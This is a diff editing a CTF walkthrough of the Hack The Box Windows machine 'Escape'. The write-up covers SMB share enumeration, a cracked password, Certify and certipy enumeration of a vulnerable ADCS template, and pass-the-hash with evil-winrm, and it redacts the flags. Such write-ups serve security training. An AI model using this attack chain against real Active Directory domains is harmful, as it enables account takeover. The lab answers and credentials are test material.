@@ -1,4 +1,4 @@
-# ESCAPE
+# Escape
 
 [Machine link](https://app.hackthebox.com/machines/Escape)
 
@@ -13,7 +13,7 @@
 | **Release Date** | 2023-02-25                                                                                                             |
 | **Retire Date**  | 2023-06-17                                                                                                             |
 | **IP**           | `10.129.9.86`                                                                                                          |
-| **Techniques**   | SMB guest share enumeration, MSSQL xp_dirtree NTLM coercion, NTLMv2 cracking, WinRM, ADCS ESC1, Pass-the-Hash          |
+| **Techniques**   | SMB guest share enumeration, MSSQL `xp_dirtree` NTLM coercion (`Responder`), NTLMv2 cracking (`hashcat`), WinRM (`evil-winrm`), ADCS `ESC1` (`Certify` / `Certipy`), Pass-the-Hash |
 | **Tags**         | `#windows` `#activedirectory` `#smb` `#mssql` `#ntlm-coercion` `#responder` `#hashcat` `#winrm` `#adcs` `#esc1` `#pth` |
 
 ---
@@ -124,7 +124,7 @@ getting file \SQL Server Procedures.pdf of size 49551 as SQL Server Procedures.p
 ❯ ls 'SQL Server Procedures.pdf'
 ```
 
-On opening the PDF, under **Bonus**, we find the credentials `PublicUser` and `GuestUserCantWrite1`
+On opening the PDF, under **Bonus**, we find the credentials `PublicUser` and `GuestUserCantWrite1`.
 
 **ans:** `GuestUserCantWrite1`
 
@@ -307,7 +307,7 @@ Mode                LastWriteTime         Length Name
 
 **ans:** `NuclearMosquito3`
 
-### Task 7 — User Flag
+### Task 7: User Flag
 
 **Submit the flag located on the Ryan.Cooper user's desktop.**
 
@@ -335,14 +335,14 @@ Mode                LastWriteTime         Length Name
 
 
 *Evil-WinRM* PS C:\Users\Ryan.Cooper\Desktop> type user.txt
-0af32a43b8c8aa61abbd5d1633fcab5b
+0af3…ab5b
 ```
 
 ### Task 8
 
 **What is the name of the vulnerable ADCS template on Escape?**
 
-ADCS stands for Active Directory Certificate Services, and we use Certify, downloaded from `https://github.com/Flangvik/SharpCollection/blob/master/NetFramework_4.7_Any/Certify.exe`
+ADCS stands for Active Directory Certificate Services, and we use `Certify`, downloaded from `https://github.com/Flangvik/SharpCollection/blob/master/NetFramework_4.7_Any/Certify.exe`:
 
 ```console
 *Evil-WinRM* PS C:\Users\Ryan.Cooper\Desktop> .\certify.exe enum-cas
@@ -404,9 +404,9 @@ Permissions
                                       sequel\Enterprise Admins           S-1-5-21-4078382237-1492182817-2568127209-519
 ```
 
-sequel\Domain Users has Enrollment Rights for the template.
+`sequel\Domain Users` has Enrollment Rights for the template.
 
-I use `certipy` to exploit it, installed from `https://github.com/ly4k/Certipy/wiki/04-%E2%80%90-Installation`
+I use `certipy` to exploit it, installed from `https://github.com/ly4k/Certipy/wiki/04-%E2%80%90-Installation`:
 
 ```console
 ❯ certipy find -u ryan.cooper -p NuclearMosquito3 -target sequel.htb -text -stdout -vulnerable
@@ -544,7 +544,7 @@ Certipy v5.1.0 - by Oliver Lyak (ly4k)
 
 **ans:** `a52f78e4c751e5f5e17e1e9f3e58f4ee`
 
-### Task 10 — Root Flag
+### Task 10: Root Flag
 
 Now I log in with the hash via pass-the-hash:
 
@@ -570,5 +570,5 @@ Mode                LastWriteTime         Length Name
 
 
 *Evil-WinRM* PS C:\Users\Administrator\Desktop> type root.txt
-f4dbf49a7b2ee08aef653b70301d0f8f
+f4db…0f8f
 ```
